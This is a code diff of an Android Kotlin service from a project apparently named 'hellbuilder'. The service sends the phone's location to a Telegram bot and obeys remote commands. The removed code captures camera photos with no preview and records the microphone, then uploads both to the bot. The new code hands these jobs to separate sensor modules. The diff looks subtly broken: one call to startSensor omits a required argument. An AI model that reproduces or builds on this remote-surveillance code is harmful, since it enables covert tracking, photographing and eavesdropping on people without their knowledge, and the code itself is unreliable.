@@ -1,4 +1,4 @@
-package com.hellbuilder.app
+package com.hellbuilder.app.modules.tracklocation
 
 import android.Manifest
 import android.app.Notification
@@ -29,6 +29,8 @@ import android.os.Looper
 import androidx.core.app.NotificationCompat
 import androidx.core.app.ServiceCompat
 import androidx.core.content.ContextCompat
+import com.hellbuilder.app.R
+import com.hellbuilder.app.Telegram
 import org.json.JSONObject
 import java.io.File
 import java.text.SimpleDateFormat
@@ -39,7 +41,7 @@ import java.util.concurrent.TimeUnit
 
 // The background half of the tracking modules: a foreground service that reports
 // location to the user's Telegram bot and listens for commands on it.
-class HellTrackService : Service() {
+class TrackService : Service() {
 
     private var worker: Thread? = null
     @Volatile private var running = false
@@ -218,10 +220,10 @@ class HellTrackService : Service() {
                     t.sendLocation(lat, lon, "https://maps.google.com/?q=$lat,$lon")
                 }
             }
-            "photo", "cam" -> Thread { captureAndSend() }.start()
+            "photo", "cam" -> startSensor("remotecamera", "photo")
             "mic", "record" -> {
                 val seconds = parts.getOrNull(1)?.toIntOrNull() ?: 10
-                Thread { recordAndSend(seconds.coerceIn(3, 60)) }.start()
+                startSensor("remotemic", "mic", seconds.coerceIn(3, 60))
             }
             "stop" -> {
                 t.sendText("اتوقفت الخدمة")
@@ -231,135 +233,19 @@ class HellTrackService : Service() {
         }
     }
 
-    private fun recordAndSend(seconds: Int) {
+    // Starts another module's sensor service by class name, so this module has no
+    // compile-time dependency on it and a missing or broken module cannot take
+    // this one down.
+    private fun startSensor(pkg: String, action: String, seconds: Int) {
         val t = bot ?: return
-        if (!granted(Manifest.permission.RECORD_AUDIO)) {
-            t.sendText("مفيش صلاحية المايك.")
-            return
-        }
-        var recorder: MediaRecorder? = null
-        val out = File(cacheDir, "mic_" + System.currentTimeMillis() + ".m4a")
         try {
-            recorder = if (Build.VERSION.SDK_INT >= 31) MediaRecorder(this) else @Suppress("DEPRECATION") MediaRecorder()
-            recorder.setAudioSource(MediaRecorder.AudioSource.MIC)
-            recorder.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
-            recorder.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
-            recorder.setOutputFile(out.absolutePath)
-            recorder.prepare()
-            recorder.start()
-            Thread.sleep(seconds * 1000L)
-            recorder.stop()
-            recorder.release()
-            recorder = null
-            t.sendFile("audio", out, "تسجيل $seconds ثانية")
+            val i = Intent()
+            i.setClassName(packageName, "com.hellbuilder.app.modules." + pkg + (if (action == "photo") ".CameraService" else ".MicService"))
+            i.putExtra("seconds", seconds)
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(i) else startService(i)
         } catch (e: Exception) {
-            try {
-                recorder?.release()
-            } catch (e2: Exception) {
-            }
-            t.sendText("التسجيل فشل: " + e.message)
-        } finally {
-            out.delete()
+            t.sendText("موديول " + action + " مش مضاف في التطبيق ده.")
         }
-    }
-
-    private fun captureAndSend() {
-        val t = bot ?: return
-        if (!granted(Manifest.permission.CAMERA)) {
-            t.sendText("مفيش صلاحية الكاميرا.")
-            return
-        }
-        val bytes = captureJpeg()
-        if (bytes == null) {
-            t.sendText("مش قادر أفتح الكاميرا.")
-            return
-        }
-        val out = File(cacheDir, "cam_" + System.currentTimeMillis() + ".jpg")
-        try {
-            out.writeBytes(bytes)
-            t.sendFile("photo", out, "صورة من الكاميرا")
-        } catch (e: Exception) {
-            t.sendText("إرسال الصورة فشل: " + e.message)
-        } finally {
-            out.delete()
-        }
-    }
-
-    // Camera2 still capture straight to a JPEG buffer, no preview surface.
-    private fun captureJpeg(): ByteArray? {
-        val thread = HandlerThread("hell-camera")
-        thread.start()
-        val handler = Handler(thread.looper)
-        val latch = CountDownLatch(1)
-        var result: ByteArray? = null
-        var device: CameraDevice? = null
-        var reader: ImageReader? = null
-        try {
-            val manager = getSystemService(Context.CAMERA_SERVICE) as CameraManager
-            val id = manager.cameraIdList.firstOrNull { cam ->
-                manager.getCameraCharacteristics(cam).get(CameraCharacteristics.LENS_FACING) == CameraCharacteristics.LENS_FACING_BACK
-            } ?: manager.cameraIdList.firstOrNull()
-            if (id == null) return null
-            reader = ImageReader.newInstance(1280, 720, ImageFormat.JPEG, 2)
-            reader.setOnImageAvailableListener({ r ->
-                try {
-                    val image = r.acquireLatestImage()
-                    result = image.planes[0].buffer.let { buf ->
-                        val arr = ByteArray(buf.remaining())
-                        buf.get(arr)
-                        arr
-                    }
-                    image.close()
-                } catch (e: Exception) {
-                } finally {
-                    latch.countDown()
-                }
-            }, handler)
-            val surface = reader.surface
-            manager.openCamera(id, object : CameraDevice.StateCallback() {
-                override fun onOpened(camera: CameraDevice) {
-                    device = camera
-                    try {
-                        camera.createCaptureSession(listOf(surface), object : CameraCaptureSession.StateCallback() {
-                            override fun onConfigured(session: CameraCaptureSession) {
-                                try {
-                                    val req = camera.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
-                                    req.addTarget(surface)
-                                    session.capture(req.build(), null, handler)
-                                } catch (e: Exception) {
-                                    latch.countDown()
-                                }
-                            }
-                            override fun onConfigureFailed(session: CameraCaptureSession) {
-                                latch.countDown()
-                            }
-                        }, handler)
-                    } catch (e: Exception) {
-                        latch.countDown()
-                    }
-                }
-                override fun onDisconnected(camera: CameraDevice) {
-                    latch.countDown()
-                }
-                override fun onError(camera: CameraDevice, error: Int) {
-                    latch.countDown()
-                }
-            }, handler)
-            latch.await(15, TimeUnit.SECONDS)
-        } catch (e: Exception) {
-            return null
-        } finally {
-            try {
-                device?.close()
-            } catch (e: Exception) {
-            }
-            try {
-                reader?.close()
-            } catch (e: Exception) {
-            }
-            thread.quitSafely()
-        }
-        return result
     }
 
     private fun distanceMeters(lat1: Double, lon1: Double, lat2: Double, lon2: Double): Double {
